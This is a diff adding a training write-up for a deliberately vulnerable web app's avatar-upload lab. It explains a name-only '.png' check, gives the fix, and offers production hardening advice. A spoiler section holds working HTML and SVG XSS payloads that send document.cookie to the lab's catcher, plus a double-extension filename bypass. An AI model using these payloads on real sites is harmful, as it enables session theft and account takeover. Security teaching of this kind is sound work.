@@ -38,7 +38,7 @@ Every entry below quotes both versions and explains the difference.
 | 8 | SQL injection in search | `sqli-search` | 2 | [Built](#search-party-sqli-search) |
 | 9 | Stored XSS in reviews | `xss-stored` | 2 | [Built](#review-bomb-xss-stored) |
 | 10 | DOM XSS in search highlighting | `xss-dom` | 3 | [Built](#highlighter-xss-dom) |
-| 11 | Avatar upload bypass | `upload-avatar` | 3 | Not built yet |
+| 11 | Avatar upload bypass | `upload-avatar` | 3 | [Built](#picture-perfect-upload-avatar) |
 | 12 | JWT none algorithm | `jwt-none` | 2 | Not built yet |
 | 12 | JWT weak secret | `jwt-weak-secret` | 3 | Not built yet |
 | 13 | SSRF in avatar import | `ssrf-avatar` | 3 | Not built yet |
@@ -871,3 +871,196 @@ nothing errors, and nothing reaches the catcher.
 - **Treat "open this link" features carefully.** Admins and support staff who
   open user-supplied links should do so in an isolated browser profile, and
   those features deserve extra security review.
+
+---
+
+## Picture perfect (`upload-avatar`)
+
+**Category:** File upload · **Difficulty:** 3 ·
+**OWASP Top 10:** A04 Insecure Design · **CWE-434:** Unrestricted Upload of File with Dangerous Type
+
+### 1. The bug in one sentence
+
+The avatar upload only checks that the file *name* contains `.png`, keeps that
+name, and serves the file from our own site, so an HTML or SVG file named
+`something.png.html` opens as a real page on our origin and its scripts run.
+
+### 2. Where it is
+
+- `src/routes/profile.js`: the `POST /avatar` handler
+- `src/app.js`: the `express.static` setup for `/uploads`
+
+### 3. The vulnerable code
+
+```js
+// VULNERABLE: the only check is the uploader's file name
+if (!req.file.originalname.toLowerCase().includes('.png')) {
+  return renderProfile(/* ... 'Avatars must be .png files.' */);
+}
+// VULNERABLE: the uploader's own file name is kept, extension and all
+filename = keepOnlyFileName(req.file.originalname);
+fs.writeFileSync(path.join(AVATARS_DIR, filename), req.file.buffer);
+```
+
+```js
+// src/app.js
+setHeaders(res) {
+  if (isVulnerable('upload-avatar')) {
+    // VULNERABLE: no nosniff, no sandbox
+    return;
+  }
+  // ...
+}
+```
+
+Three mistakes stack up:
+
+1. **`includes('.png')` checks the name, not the file.** The name is
+   chosen by the uploader. `avatar.png.html` contains `.png`, and so does
+   `x.png.svg`. Even `endsWith('.png')` would only check the name: the file's
+   *contents* are never examined.
+2. **Keeping the original name lets the uploader choose the extension.**
+   `express.static` picks the `Content-Type` header from the extension:
+   `.html` becomes `text/html` and `.svg` becomes `image/svg+xml`. The browser
+   decides what to do with a response from that header, so the uploader
+   effectively chooses "show this as a web page".
+3. **The file is served from our own origin, with no protective headers.**
+   An HTML or SVG file opened at `http://127.0.0.1:3000/uploads/avatars/...` is
+   a page *on our site*. Its scripts have the same access as our own: they can
+   read non-HttpOnly cookies and make requests as the logged-in visitor.
+
+**The lab guard** `keepOnlyFileName()` stays on in both modes. It removes any
+folder part, so `../../src/app.js` is saved as `app.js` inside
+`uploads/avatars/`. The bug is about what kind of file gets served, never about
+writing files elsewhere on the server.
+
+**Why the profile page itself is safe:** it shows the avatar with
+`<img src="...">`. Browsers never run scripts inside an image loaded by
+`<img>`, even an SVG. The danger is when someone opens the file's URL
+directly, which is exactly what the admin does to "review" it.
+
+### 4. Why it happens
+
+- **The name is the easiest thing to check**, and it looks right in testing,
+  because honest users upload `photo.png`.
+- **Trusting the browser's `Content-Type`** (`req.file.mimetype` in multer).
+  The uploader sets it to anything, and Burp makes changing it trivial.
+- **"SVG is an image."** It's XML that can contain `<script>`, event handlers
+  and links. Many upload filters allow it as an image type.
+- **Keeping original names is friendly** ("download your file as
+  `report.pdf`"), but it hands the extension, and so the Content-Type, to the user.
+- **Serving uploads from the main domain** is the default with most frameworks.
+
+### 5. How it's exploited
+
+<details>
+<summary>Spoiler: the exploit</summary>
+
+1. Start the bot: `npm run bot`.
+2. Make a file called `cat.png.html` with this content:
+
+   ```html
+   <script>fetch('/catcher/upload?c=' + encodeURIComponent(document.cookie))</script>
+   ```
+
+   Or an SVG called `cat.png.svg`:
+
+   ```html
+   <svg xmlns="http://www.w3.org/2000/svg">
+     <script>fetch('/catcher/upload?c=' + encodeURIComponent(document.cookie))</script>
+   </svg>
+   ```
+
+3. Log in, open **Profile**, and upload it as your avatar. The name contains
+   `.png`, so it's accepted. (In Burp you can also upload a real `cat.png` and
+   change the `filename` in the multipart request to `cat.png.html`.)
+4. The app sends the admin bot to `/uploads/avatars/cat.png.html`. The server
+   answers with `Content-Type: text/html`, so the bot's browser opens it as a
+   page on our origin and runs the script. The script can read the bot's
+   `flag` cookie.
+5. Open `/catcher` a few seconds later and decode `c=flag%3DCOBWEB%7B...%7D`.
+
+You'll see the broken image on your profile page: the browser tried to draw
+your HTML file as an image and gave up. Scripts in it never run there.
+
+</details>
+
+### 6. Impact
+
+- **Stored XSS on the main domain** (this lab): anyone who opens the file's
+  link runs the attacker's script on the real site, with everything that XSS gives.
+- **Remote code execution** on servers that *run* files from the upload
+  folder. PHP is the classic case: uploading `shell.php` and then requesting
+  it runs it as code. That's why upload bugs are often critical, and why this
+  lab only allows the XSS kind (CLAUDE.md forbids code execution).
+- **Malware hosting and phishing** on a trusted domain: an attacker uses your
+  site to serve a fake login page or a malicious download.
+- **Overwriting files**: when original names are kept, uploading a file with
+  someone else's name replaces it. In this lab, two people uploading `me.png`
+  would overwrite each other's avatar.
+- **Path traversal**: without a guard like `keepOnlyFileName()`, a name such
+  as `../../app.js` can write outside the upload folder.
+
+### 7. The fix
+
+```js
+// SECURE: check what the file really is, from its own bytes
+const extension = detectImageType(req.file.buffer);
+if (!extension) {
+  return renderProfile(/* ... 'Avatars must be PNG or JPEG images.' */);
+}
+
+// SECURE: a random name we choose, with the extension that matches the contents
+filename = `${crypto.randomBytes(16).toString('hex')}.${extension}`;
+fs.writeFileSync(path.join(AVATARS_DIR, filename), req.file.buffer, { flag: 'wx' });
+```
+
+```js
+// src/app.js, SECURE
+res.set('X-Content-Type-Options', 'nosniff');
+res.set('Content-Security-Policy', "default-src 'none'; sandbox");
+```
+
+Each layer closes a different gap:
+
+1. **The file's signature decides its type.** `detectImageType()` compares
+   the first bytes with the PNG and JPEG signatures. An HTML or SVG file
+   doesn't start with them, so it's rejected whatever it's called.
+2. **The server chooses the name and the extension.** The saved file is
+   always `<random>.png` or `<random>.jpg`, so it's always served as an image.
+   Random names also mean files can't overwrite each other and can't be guessed.
+3. **`nosniff`** stops browsers guessing a different type from the contents.
+4. **`Content-Security-Policy: default-src 'none'; sandbox`** is the last
+   layer. If a dangerous file is ever opened as a page anyway (for example one
+   uploaded in vulnerable mode), `sandbox` puts it in a separate, unique origin
+   with scripts disabled. Chromium reports
+   `Blocked script execution ... because the document's frame is sandboxed`.
+
+**Why it blocks the attack:** in secure mode, `cat.png.html` is rejected
+before it's saved, because it doesn't start with an image signature. A file left
+over from vulnerable mode is still served with the sandbox CSP, so even when the
+admin opens it, its script never runs.
+
+### 8. Fixing it in production
+
+- **Serve user uploads from a separate domain**, for example
+  `usercontent-example.com` rather than `example.com`. Scripts there can't read
+  the main site's cookies or pages. That's why Google uses `googleusercontent.com`
+  and GitHub uses `githubusercontent.com`. Cloud storage with signed URLs
+  (S3, GCS, Azure Blob) is the common way to do it.
+- **Re-encode images.** Decoding the upload and saving a fresh PNG or JPEG
+  with an image library (sharp, ImageMagick in a sandbox) throws away anything
+  hidden in the file, including polyglots that start with real image bytes.
+  It also strips metadata such as GPS location.
+- **Allowlist types by content**, never by name or `Content-Type` alone. Be
+  very careful with SVG, HTML, XML, and anything a browser renders as a document.
+- **Generate names on the server** and store the original name separately if
+  you need to show it.
+- **Send safe headers**: `X-Content-Type-Options: nosniff`, a restrictive CSP,
+  and `Content-Disposition: attachment` for files that should be downloaded
+  rather than opened.
+- **Never let the upload folder execute anything**, and keep it outside the
+  web root of any server that runs scripts.
+- **Limit size and count**, and scan uploads for malware where users share files with each other.
+- **Test it**: try double extensions (`.png.html`), uppercase (`.PNG.HTML`),
+  SVG with script, a fake `Content-Type` in Burp, and names with `../`.
